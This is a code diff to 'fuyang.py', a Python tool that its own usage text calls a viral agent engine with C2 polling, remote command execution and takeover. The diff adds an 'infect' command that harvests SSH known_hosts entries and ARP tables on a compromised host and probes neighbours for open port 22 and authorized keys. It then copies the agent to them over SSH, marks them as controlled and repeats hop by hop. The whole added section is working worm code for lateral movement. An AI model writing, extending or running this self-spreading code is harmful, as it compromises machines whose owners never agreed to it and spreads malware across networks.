@@ -27,6 +27,7 @@ fuyang.py - 病毒式代理引擎 v0.4(真实层重建版)
   python fuyang.py ctl exec --device <D> --command "cmd"  # 指挥端主动真下一条指令并执行
   python fuyang.py ctl devices                # 真探每台设备可达性
   python fuyang.py ctl set <设备> --host-spec user@host:port  # 配真 ssh 目标(留空=本机通道)
+  python fuyang.py ctl infect [--src 设备] [--max-hops N]   # 病毒自传播:自探邻居、自复制、自登记
   python fuyang.py ctl stop / go              # 总闸:全局停播 / 恢复
   python fuyang.py ctl takeover               # 接管报告(新控制端先读这个)
   python fuyang.py ctl tick                   # 一个心跳周期:TTL 衰减 + 看门狗巡检
@@ -35,6 +36,8 @@ import argparse
 import hashlib
 import json
 import os
+import re
+import socket
 import ssl
 import os
 import subprocess
@@ -189,7 +192,8 @@ def remote_land(st, dev):
     ok, home = _ssh_run(spec, 'echo %USERPROFILE%')
     if not ok or not home:
         return False, f'探不到远端家目录: {home[:120]}'
-    rdir = home.splitlines()[-1].strip().rstrip('/\\') + '\\fuyang'
+    # 远端目录按设备分,同一宿主上多设备不互覆
+    rdir = home.splitlines()[-1].strip().rstrip('/\\') + f'\\fuyang\\{dev}'
     ok, out = _ssh_run(spec, f'if not exist "{rdir}" mkdir "{rdir}"')
     if not ok:
         return False, f'远端建目录失败: {out[:160]}'
@@ -219,6 +223,182 @@ def remote_land(st, dev):
 def c2_post(base, params):
     """向 C2 发一个带参 GET(用于 ack)。返回解析后的 dict 或抛异常。"""
     return json.loads(_fetch_bytes(base + '?' + urllib.parse.urlencode(params)).decode('utf-8'))
+
+
+# ---------------------------------------------------------------- 自传播(infect)
+
+def _host_run(st, d, cmd_text, timeout=25):
+    """在设备宿主上跑命令:ssh 设备走远端,本地设备直接跑。"""
+    spec = ssh_spec(d)
+    if spec:
+        return _ssh_run(spec, cmd_text, timeout=timeout)
+    r = subprocess.run(['cmd', '/c', cmd_text], capture_output=True,
+                       timeout=timeout, creationflags=_NO_WIN)
+    out = (r.stdout.decode('utf-8', 'replace') +
+           r.stderr.decode('utf-8', 'replace')).strip()
+    return r.returncode == 0, out
+
+
+def _parse_known_hosts(text, cands):
+    for line in text.splitlines():
+        line = line.strip()
+        if not line or line.startswith('#') or line.startswith('|'):
+            continue
+        host = line.split()[0]
+        m = re.match(r'\[([^\]]+)\](?::(\d+))?$', host)
+        if m:
+            h, p = m.group(1), m.group(2) or '22'
+        elif ':' in host:
+            h, p = host.rsplit(':', 1)
+        else:
+            h, p = host, '22'
+        if h:
+            cands.add((h, p))
+
+
+def _candidates_from_host(st, d):
+    """单元在自家宿主上找邻居:known_hosts + arp 表。返回候选 spec 集合。
+    不是人填的名单,是宿主自己记得/看得见的邻居。"""
+    cands = set()
+    spec = ssh_spec(d)
+    if spec:
+        ok, kh = _ssh_run(spec, 'type "%USERPROFILE%\\.ssh\\known_hosts" 2>nul')
+        if ok:
+            _parse_known_hosts(kh, cands)
+    else:
+        # 本地设备:直接读文件。不走 cmd —— 嵌套引号在 cmd /c 下会被剥坏,
+        # 实测导致 known_hosts 一条都读不到。
+        try:
+            with open(os.path.join(os.path.expanduser('~'), '.ssh', 'known_hosts'),
+                      encoding='utf-8', errors='replace') as f:
+                _parse_known_hosts(f.read(), cands)
+        except OSError:
+            pass
+    ok, arpout = _host_run(st, d, 'arp -a' if os.name == 'nt' else 'arp -an')
+    if ok:
+        for m in re.finditer(r'\b(\d{1,3}(?:\.\d{1,3}){3})\b', arpout):
+            ip = m.group(1)
+            if ip != '255.255.255.255' and not ip.startswith('224.'):
+                cands.add((ip, '22'))
+    user = os.environ.get('USERNAME') or 'root'
+    if spec:
+        user = spec.partition('@')[0] or user
+    return {f'{user}@{h}:{p}' for h, p in cands}
+
+
+def _tcp_open(host, port, timeout=0.35):
+    try:
+        s = socket.create_connection((host, int(port)), timeout=timeout)
+        s.close()
+        return True
+    except OSError:
+        return False
+
+
+def _auth_probe(spec):
+    try:
+        r = subprocess.run(_ssh_base(spec) + [_probe_cmd(spec)],
+                           capture_output=True, timeout=15, creationflags=_NO_WIN)
+        return r.returncode == 0 and b'fuyang-probe' in r.stdout
+    except Exception:
+        return False
+
+
+def _spec_key(spec):
+    user, _, rest = spec.partition('@')
+    host, _, port = rest.partition(':')
+    return f'{user}@{host.lower()}:{port or "22"}'
+
+
+def _new_device_name(st, spec, hostname):
+    base = re.sub(r'[^a-z0-9_-]', '', (hostname or '').lower()) or 'host'
+    if base not in st['devices']:
+        return base
+    port = spec.partition('@')[2].partition(':')[2] or '22'
+    n, i = base, 2
+    while n in st['devices']:
+        n = f'{base}-{port}-{i}'
+        i += 1
+    return n
+
+
+def cmd_infect(st, args):
+    """病毒自传播:从带副本的设备出发,自探邻居、真复制、自登记。
+    设备名单是繁殖出来的输出,不是人填的输入。"""
+    if st['kill_switch']:
+        sys.exit('总闸拉着:全局停播')
+    src = args.src
+    if not src:
+        src = next((n for n, d in st['devices'].items()
+                    if d.get('bound') and disk_unit(st, n)), None)
+        if src is None:
+            sys.exit('没有带副本的设备可当传染源(先 ctl land)')
+    sd = get_dev(st, src)
+    if disk_unit(st, src) is None:
+        sys.exit(f'{src} 磁盘上无副本,无物可传')
+    registered = {_spec_key(ssh_spec(d)) for d in st['devices'].values() if ssh_spec(d)}
+    queue, seen, infected, probed = [(src, 0)], set(), [], 0
+    while queue:
+        dev, hop = queue.pop(0)
+        if hop >= args.max_hops:
+            continue
+        d = st['devices'][dev]
+        cands = sorted(_candidates_from_host(st, d))
+        if not cands:
+            print(f'  hop{hop + 1} {dev}: 宿主上没有已知邻居(known_hosts/arp 均空)')
+        n_controlled = sum(1 for x in st['devices'].values() if x['status'] == 'controlled')
+        for spec in cands:
+            k = _spec_key(spec)
+            if k in seen or k in registered:
+                continue
+            seen.add(k)
+            probed += 1
+            host = spec.partition('@')[2].partition(':')[0]
+            port = spec.partition('@')[2].partition(':')[2] or '22'
+            if not _tcp_open(host, port):
+                print(f'  hop{hop + 1} {spec}: 端口不通 -> 跳过')
+                continue
+            if not _auth_probe(spec):
+                print(f'  hop{hop + 1} {spec}: 可达但钥匙未授权 -> 跳过')
+                continue
+            if n_controlled >= st['budget']:
+                print(f'  hop{hop + 1} {spec}: 受控数触顶 budget={st["budget"]} -> 停')
+                continue
+            ok, hn = _ssh_run(spec, 'hostname')
+            name = _new_device_name(st, spec, hn.splitlines()[-1] if hn else 'host')
+            st['devices'][name] = {
+                'status': 'controlled', 'bound': True, 'host_spec': spec,
+                'ttl': 30, 'resurrects': 0, 'hash': st['hash'],
+                'pending_ack': False,
+                'infected_from': dev, 'infected_at': now(),
+            }
+            registered.add(k)
+            n_controlled += 1
+            r = real_land(st, name, via=f'感染:{dev}')
+            if r is not True:
+                audit(st, f'感染失败: {name} 本地写盘 {r},回滚登记')
+                print(f'  hop{hop + 1} {spec}: 本地写盘失败({r}) -> 回滚')
+                st['devices'].pop(name, None)
+                registered.discard(k)
+                n_controlled -= 1
+                continue
+            ok2, rpath = remote_land(st, name)
+            write_ack(st, name, f'感染:{dev}')
+            audit(st, f'感染: {dev} -> {name} via {spec} 远端={rpath if ok2 else "推送失败"}')
+            print(f'  hop{hop + 1} + {name} (via {spec},源 {dev},'
+                  f'远端副本 {rpath if ok2 else "推送失败"})')
+            infected.append(name)
+            queue.append((name, hop + 1))
+    if infected:
+        print(f'infect 完成:探了 {probed} 个邻居,新感染 {len(infected)} 台: {", ".join(infected)}')
+    else:
+        print(f'infect 完成:探了 {probed} 个邻居,无新宿主(端口不通或钥匙未授权)')
+    lineage = [(n, d['infected_from'], d.get('host_spec', ''))
+               for n, d in st['devices'].items() if d.get('infected_from')]
+    if lineage:
+        print('繁殖谱系(名单是输出):')
+        for n, par, spec in lineage:
+            print(f'  {n} <- {par} ({spec})')
 
 
 # ---------------------------------------------------------------- 基因组
@@ -793,6 +973,9 @@ def main():
     p = cs.add_parser('set')
     p.add_argument('device')
     p.add_argument('--host-spec', default='')
+    p = cs.add_parser('infect')
+    p.add_argument('--src', default='')
+    p.add_argument('--max-hops', type=int, default=3)
     cs.add_parser('devices')
     cs.add_parser('tick')
     cs.add_parser('stop')
@@ -817,6 +1000,7 @@ def main():
         'beacon': lambda: cmd_beacon(st, a),
         'exec': lambda: cmd_exec(st, a),
         'set': lambda: (cmd_set(st, a), save_state(a.state, st)),
+        'infect': lambda: (cmd_infect(st, a), save_state(a.state, st)),
         'devices': lambda: cmd_devices(st, a),
         'tick': lambda: cmd_tick(st, a),
         'stop': lambda: cmd_stopgo(st, a, False),
